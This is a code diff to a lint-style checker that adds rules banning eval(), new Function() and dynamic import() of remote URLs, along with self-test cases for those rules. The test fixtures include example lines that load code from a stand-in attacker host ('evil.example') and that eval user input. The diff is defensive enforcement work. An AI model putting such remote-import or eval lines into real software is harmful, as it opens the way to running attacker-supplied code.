@@ -103,6 +103,24 @@ function codeLines(src) {
 
 const ANY_PATTERNS = [/:\s*any\b/, /\bas\s+any\b/, /<\s*any\s*>/, /\bany\s*\[\s*\]/];
 const UNKNOWN_CAST = /\bas\s+unknown\s+as\b/;
+
+/**
+ * 🔒 rules.md §1 bans four things together: `dangerouslySetInnerHTML`, `eval`, `new Function`, and
+ * dynamic `import()` of remote URLs. Until 2026-08-07 only the FIRST was enforced anywhere — no
+ * `no-eval`, no `no-implied-eval`, no `no-new-func` in eslint.config.mjs, and no rule here. A
+ * written guardrail with zero enforcement is a comment.
+ *
+ * This also sits directly under the Web Store's remote-code policy, where the answer on the
+ * Privacy tab is a flat "No". These rules are what make that answer checkable.
+ *
+ * ⚠️ `wasm-unsafe-eval` CONTAINS the substring "unsafe-eval", and it is a legitimate, audited CSP
+ * directive (hash-wasm's Argon2id). EVAL_CALL is anchored on a call — `eval(` — so the CSP string
+ * cannot trip it. Never loosen that to a bare /eval/.
+ */
+const EVAL_CALL = /(^|[^.\w])eval\s*\(/;
+const NEW_FUNCTION = /\bnew\s+Function\s*\(/;
+/** Dynamic import of an http(s) URL. A local `import('./x')` is normal and must not fire. */
+const REMOTE_IMPORT = /\bimport\s*\(\s*[`'"]https?:\/\//;
 /** Matched against the RAW line: these directives live inside comments, which codeLines() blanks. */
 const TS_SUPPRESS = /@ts-(?:ignore|expect-error|nocheck)\b/;
 
@@ -165,6 +183,18 @@ function checkLine({ codeLine, rawLine, prevRawLine, inCore }) {
     hits.push('`@ts-*` suppression (needs reason + task ref)');
   }
 
+  // 🔒 rules.md §1 — remote code. Banned outright; no reason comment makes these acceptable, which
+  // is why they are not gated on hasReason() the way `any` and `as unknown as` are.
+  if (EVAL_CALL.test(codeLine)) {
+    hits.push('eval() — banned outright (rules.md §1, Web Store remote-code policy)');
+  }
+  if (NEW_FUNCTION.test(codeLine)) {
+    hits.push('new Function() — banned outright (rules.md §1)');
+  }
+  if (REMOTE_IMPORT.test(rawLine)) {
+    hits.push('dynamic import() of a remote URL — banned outright (rules.md §1)');
+  }
+
   return hits;
 }
 
@@ -201,6 +231,11 @@ function selfTest() {
     ['@ts-nocheck, bare', '// @ts-nocheck\nconst v = f();', false, '@ts-*'],
     ['@ts-ignore, punctuation only', '// @ts-ignore !\nconst v = f();', false, '@ts-*'],
     ['@ts-ignore under an empty comment', '//\n// @ts-ignore\nconst v = f();', false, '@ts-*'],
+    ['eval call', 'const v = eval(userInput);', false, 'eval()'],
+    ['eval with space', 'eval (x);', false, 'eval()'],
+    ['new Function', 'const f = new Function("return 1");', false, 'new Function()'],
+    ['remote dynamic import', "await import('https://evil.example/x.js');", false, 'remote URL'],
+    ['remote dynamic import, double quotes', 'await import("http://evil.example/x.js");', false, 'remote URL'],
   ];
 
   // [name, source, inCore] — every one of these is legal and must stay silent
@@ -216,6 +251,14 @@ function selfTest() {
     ['justified @ts-ignore, reason above', '// upstream d.ts is wrong here (task 1.4.4)\n// @ts-ignore\nconst v = f();', false],
     ['`anyOf` is not `any`', 'const s = { anyOf: [] };', false],
     ['a word ending in any', 'const company = 1;', false],
+    // 🔒 The one that matters most: 'wasm-unsafe-eval' is a legitimate CSP directive that CONTAINS
+    // the substring "unsafe-eval". A bare /eval/ rule would fire on every build and get switched
+    // off. EVAL_CALL is anchored on the call parenthesis, so this must stay silent.
+    ["'wasm-unsafe-eval' in a CSP string", `const csp = "script-src 'self' 'wasm-unsafe-eval'";`, false],
+    ['a local dynamic import is normal', "const m = await import('./chunk.js');", false],
+    ['a method named eval on an object', 'const r = parser.eval(expr);', false],
+    ['the word evaluate', 'function evaluate(x) { return x; }', false],
+    ['retrieval, which contains "eval"', 'const retrieval = 1;', false],
   ];
 
   const failures = [];
